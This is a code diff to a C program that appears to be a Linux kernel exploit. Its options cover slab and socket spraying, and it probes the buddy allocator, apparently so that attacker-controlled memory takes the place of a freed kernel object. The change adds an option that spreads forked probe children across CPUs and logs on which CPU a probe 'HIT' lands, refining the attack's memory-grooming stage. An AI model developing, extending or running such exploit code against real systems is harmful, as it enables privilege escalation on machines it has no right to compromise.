@@ -302,8 +302,33 @@ static int helper_oracle(uint64_t S, int *hit_j, uint64_t *fast,
  * before system order-3 churn can steal it from buddy.  Each probed child
  * builds its pile on demand, then H checks whether its mm lies in S.
  * --------------------------------------------------------------------- */
-struct pshm { volatile int cmd, ready, done, made; };
-static int g_batch = 0, g_batch_step = 12;
+struct pshm { volatile int cmd, ready, done, made, cpu; };
+static int g_batch = 0, g_batch_step = 12, g_batch_spread = 0;
+
+static int get_online_cpus(int *cpus, int max) {
+    FILE *f = fopen("/sys/devices/system/cpu/online", "r");
+    int n = 0;
+    if (f) {
+        char buf[128] = {0};
+        if (fgets(buf, sizeof buf, f)) {
+            char *p = buf;
+            while (*p && n < max) {
+                int a = 0, b = 0;
+                if (sscanf(p, "%d-%d", &a, &b) == 2) {
+                    for (int c = a; c <= b && n < max; c++) cpus[n++] = c;
+                } else if (sscanf(p, "%d", &a) == 1) {
+                    cpus[n++] = a;
+                } else break;
+                p = strchr(p, ',');
+                if (!p) break;
+                p++;
+            }
+        }
+        fclose(f);
+    }
+    if (!n) { for (int i = 0; i < max; i++) cpus[i] = i; n = max; }
+    return n;
+}
 static int g_probe_idx;
 
 static volatile int g_probe_go;
@@ -312,7 +337,7 @@ static void probe_sig(int sig) { (void)sig; g_probe_go = 1; }
 static void probe_child(struct pshm *sh) {
     prctl(PR_SET_PDEATHSIG, SIGKILL, 0, 0, 0);
     if (getppid() == 1) _exit(0);
-    pin_cpu(g_parent_cpu);
+    pin_cpu(sh->cpu);
     struct sigaction sa;
     memset(&sa, 0, sizeof sa);
     sa.sa_handler = probe_sig;
@@ -407,6 +432,7 @@ int main(int argc, char **argv) {
         else if (!strcmp(argv[i], "--helper-only")) g_helper_only = 1;
         else if (!strcmp(argv[i], "--batch") && i + 1 < argc) g_batch = atoi(argv[++i]);
         else if (!strcmp(argv[i], "--batch-step") && i + 1 < argc) g_batch_step = atoi(argv[++i]);
+        else if (!strcmp(argv[i], "--batch-spread")) g_batch_spread = 1;
         else {
             printf("usage: %s [--pre-slabs N] [--post-slabs N] [--burst-socks N]"
                    " [--spray-socks N] [--probe] [--no-spray] [--threads N]"
@@ -672,14 +698,20 @@ int main(int argc, char **argv) {
         else {
             memset(ps, 0, (size_t)g_batch * sizeof(struct pshm));
             int nf = 0;
+            int cpus[16], ncpu = get_online_cpus(cpus, 16);
+            if (!g_batch_spread) { ncpu = 1; cpus[0] = g_parent_cpu; }
             pid_t *pp = calloc((size_t)g_batch, sizeof(pid_t));
             for (int i = 0; i < g_batch; i++) {
+                int c = cpus[i % ncpu];
+                ps[i].cpu = c;
+                pin_cpu(c);
                 pid_t p = fork();
                 if (p == 0) { probe_child(&ps[i]); _exit(0); }
                 if (p < 0) { printf("[rc] batch fork failed at %d errno=%d\n", i, errno); break; }
                 pp[i] = p;
                 nf++;
             }
+            pin_cpu(g_parent_cpu);
             printf("[rc] batch forked=%d t=%llums\n", nf,
                    (unsigned long long)(now_ms() - t0));
             fflush(stdout);
@@ -700,8 +732,8 @@ int main(int argc, char **argv) {
                 tested++;
                 if (hit) {
                     hits++;
-                    printf("[rc] batch HIT idx=%d j=%d fast=%llu max1=%llu max2=%llu t=%llums\n",
-                           i, hitj, (unsigned long long)fast,
+                    printf("[rc] batch HIT idx=%d cpu=%d j=%d fast=%llu max1=%llu max2=%llu t=%llums\n",
+                           i, ps[i].cpu, hitj, (unsigned long long)fast,
                            (unsigned long long)m1, (unsigned long long)m2,
                            (unsigned long long)(now_ms() - t0));
                     fflush(stdout);
